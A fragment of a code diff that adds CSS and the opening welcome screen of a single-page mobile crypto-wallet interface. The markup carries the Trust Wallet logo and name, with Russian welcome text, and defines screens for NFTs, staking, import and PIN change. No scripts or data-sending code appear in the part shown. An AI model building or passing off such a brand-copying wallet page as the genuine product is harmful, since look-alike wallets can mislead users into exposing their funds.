+.mw-addr-copy{width:30px;height:30px;border-radius:8px;background:#fff;border:none;cursor:pointer;display:flex;align-items:center;justify-content:center;color:#3375BB;flex-shrink:0;box-shadow:0 1px 4px rgba(0,0,0,.08)}
+
+/* Transaction history */
+.tx-section-hdr{display:flex;align-items:center;justify-content:space-between;margin:20px 0 12px}
+.tx-section-title{font-size:15px;font-weight:700;color:#1C1C1E}
+.tx-see-all{font-size:13px;color:#3375BB;font-weight:600}
+.tx-item{display:flex;align-items:center;gap:12px;padding:11px 0;border-bottom:1px solid rgba(0,0,0,.05)}
+
+/* Account hero upgrade */
+.acc-hero{background:linear-gradient(160deg,#1C3560 0%,#0F1F42 100%);padding:max(env(safe-area-inset-top,28px),28px) 20px 24px;display:flex;flex-direction:column;align-items:center;border-bottom:none}
+.acc-avatar{width:72px;height:72px;border-radius:50%;background:linear-gradient(135deg,#4A8FD4,#3375BB);display:flex;align-items:center;justify-content:center;margin-bottom:12px;box-shadow:0 6px 24px rgba(51,117,187,.4);border:3px solid rgba(255,255,255,.15)}
+.acc-name{font-size:18px;font-weight:700;color:#fff;margin-bottom:4px}
+.acc-addr{font-size:12px;color:rgba(255,255,255,.5);font-family:monospace;max-width:220px;text-align:center;word-break:break-all;line-height:1.5}
+.acc-copy-btn{margin-top:10px;padding:8px 20px;border-radius:20px;background:rgba(255,255,255,.1);border:1px solid rgba(255,255,255,.15);color:rgba(255,255,255,.85);font-size:13px;font-weight:600;cursor:pointer;display:flex;align-items:center;gap:6px}
+.acc-bal-pill{background:rgba(255,255,255,.1);border:1px solid rgba(255,255,255,.12);border-radius:20px;padding:6px 16px;font-size:14px;font-weight:700;color:#fff;margin-top:12px}
+.acc-bal-pill-sub{font-size:11px;color:rgba(255,255,255,.5);font-weight:500;margin-top:1px;text-align:center}
+.acc-section{background:#fff;border-radius:18px;margin:12px 16px 0;overflow:hidden;box-shadow:0 2px 10px rgba(0,0,0,.05)}
+
+/* Nav active dot */
+.mw-nav-item.active::after{top:-11px;width:24px;height:3px;border-radius:3px}
+
+/* Better input focus */
+.field-textarea:focus,.amount-input:focus{box-shadow:0 0 0 3px rgba(51,117,187,.12)}
+.amount-row:focus-within{border-color:#3375BB;box-shadow:0 0 0 3px rgba(51,117,187,.1)}
+
+/* Sub-screen background — lighter, cleaner */
+#s5 .nav-bar,#s6 .nav-bar,#s7 .nav-bar,#s8 .nav-bar,#sStake .nav-bar,#sImport .nav-bar,#sPinChange .nav-bar{box-shadow:0 1px 0 #F2F2F7}
+
+/* Markets mover card upgrade */
+.mover-card{flex-shrink:0;width:115px;background:#fff;border-radius:16px;padding:14px 12px;display:flex;flex-direction:column;gap:5px;box-shadow:0 2px 10px rgba(0,0,0,.06)}
+.mover-price{font-size:12px;color:#8A8A8E;margin-top:1px}
+
+/* Coin row hover */
+.coin-row{transition:background .12s}
+.coin-row:active{background:#F8F8FC}
+
+/* ── NFT UPGRADES ── */
+.nft-row{display:flex;gap:12px;overflow-x:auto;padding:0 16px 16px;scrollbar-width:none}
+.nft-row::-webkit-scrollbar{display:none}
+.nft-card{flex-shrink:0;width:158px;background:#fff;border-radius:20px;overflow:hidden;box-shadow:0 4px 18px rgba(0,0,0,.13);cursor:pointer;transition:transform .14s,box-shadow .14s}
+.nft-card:active{transform:scale(.95);box-shadow:0 2px 8px rgba(0,0,0,.1)}
+.nft-img{width:158px;height:158px;display:block;overflow:hidden;position:relative}
+.nft-img svg{width:158px;height:158px;display:block}
+.nft-info{padding:10px 12px 12px}
+.nft-name{font-size:13px;font-weight:700;color:#1C1C1E;line-height:1.2}
+.nft-floor{font-size:12px;color:#8A8A8E;margin-top:3px}
+.nft-change{font-size:11px;font-weight:700;color:#0EAD69;margin-top:2px}
+.nft-buy-quick{width:100%;margin-top:8px;height:32px;border-radius:10px;background:linear-gradient(135deg,#3375BB,#5AA3F0);color:#fff;font-size:12px;font-weight:700;border:none;cursor:pointer}
+
+/* NFT Detail screen */
+#sNftDetail{background:#F5F6FA}
+.nft-detail-art-wrap{width:100%;background:#fff;overflow:hidden;flex-shrink:0}
+.nft-detail-art-wrap svg{width:100%;height:auto;display:block;max-height:340px}
+.nft-detail-body{flex:1;overflow-y:auto;padding:0 16px 100px}
+.nft-detail-card{background:#fff;border-radius:20px;padding:18px;margin-top:12px;box-shadow:0 2px 12px rgba(0,0,0,.06)}
+.nft-detail-name{font-size:22px;font-weight:800;color:#1C1C1E;letter-spacing:-.5px}
+.nft-detail-coll{display:flex;align-items:center;gap:5px;margin-top:5px;font-size:14px;color:#8A8A8E;font-weight:500}
+.nft-detail-check{width:16px;height:16px;background:#3375BB;border-radius:50%;display:inline-flex;align-items:center;justify-content:center;flex-shrink:0}
+.nft-stats-grid{display:grid;grid-template-columns:1fr 1fr 1fr;gap:1px;background:#F2F2F7;border-radius:14px;overflow:hidden;margin:16px 0 0}
+.nft-stat{background:#fff;padding:12px 8px;text-align:center}
+.nft-stat-val{font-size:15px;font-weight:700;color:#1C1C1E}
+.nft-stat-lbl{font-size:10px;color:#8A8A8E;margin-top:2px;text-transform:uppercase;letter-spacing:.4px;font-weight:600}
+.nft-traits-title{font-size:12px;font-weight:700;color:#8A8A8E;text-transform:uppercase;letter-spacing:.5px;margin:16px 0 10px}
+.nft-trait-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px}
+.nft-trait{background:#F5F6FA;border-radius:12px;padding:10px 12px;border:1px solid #EBEBF0}
+.nft-trait-type{font-size:10px;font-weight:700;color:#3375BB;text-transform:uppercase;letter-spacing:.5px}
+.nft-trait-val{font-size:13px;font-weight:600;color:#1C1C1E;margin-top:2px}
+.nft-trait-rarity{font-size:11px;color:#8A8A8E;margin-top:1px}
+.nft-buy-bar{position:fixed;bottom:0;left:0;right:0;background:#fff;padding:14px 16px;padding-bottom:max(env(safe-area-inset-bottom,14px),14px);border-top:1px solid #F2F2F7;display:flex;gap:14px;align-items:center;box-shadow:0 -4px 20px rgba(0,0,0,.08);z-index:50}
+.nft-buy-price-block{flex:1}
+.nft-buy-price-lbl{font-size:11px;color:#8A8A8E;font-weight:600;text-transform:uppercase;letter-spacing:.4px}
+.nft-buy-price-val{font-size:22px;font-weight:800;color:#1C1C1E;line-height:1.1}
+.nft-buy-price-usd{font-size:12px;color:#8A8A8E;margin-top:1px}
+.nft-buy-btn{padding:0 28px;height:54px;border-radius:27px;background:linear-gradient(135deg,#3375BB,#5AA3F0);color:#fff;font-size:16px;font-weight:700;border:none;cursor:pointer;box-shadow:0 4px 16px rgba(51,117,187,.38);white-space:nowrap}
+.nft-buy-btn:active{opacity:.88}
+</style>
+</head>
+<body>
+
+<!-- ── SCREEN 1: Welcome ── -->
+<div class="screen active" id="s1">
+  <div class="s1-hero">
+  <div class="safe-top"></div>
+  <img class="tw-logo" src="data:image/webp;base64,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" alt="Trust Wallet">
+  <div class="welcome-title">Добро пожаловать в<br>Trust Wallet</div>
+  <div class="welcome-sub">Безопасный самостоятельный кошелёк<br>для крипто, NFT и DeFi.</div>
+  <div class="s1-chips">
+    <div class="s1-chip"><div class="s1-chip-dot" style="background:#0EAD69"></div>Самостоятельное хранение</div>
+    <div class="s1-chip"><div class="s1-chip-dot" style="background:#3375BB"></div>100+ блокчейнов</div>
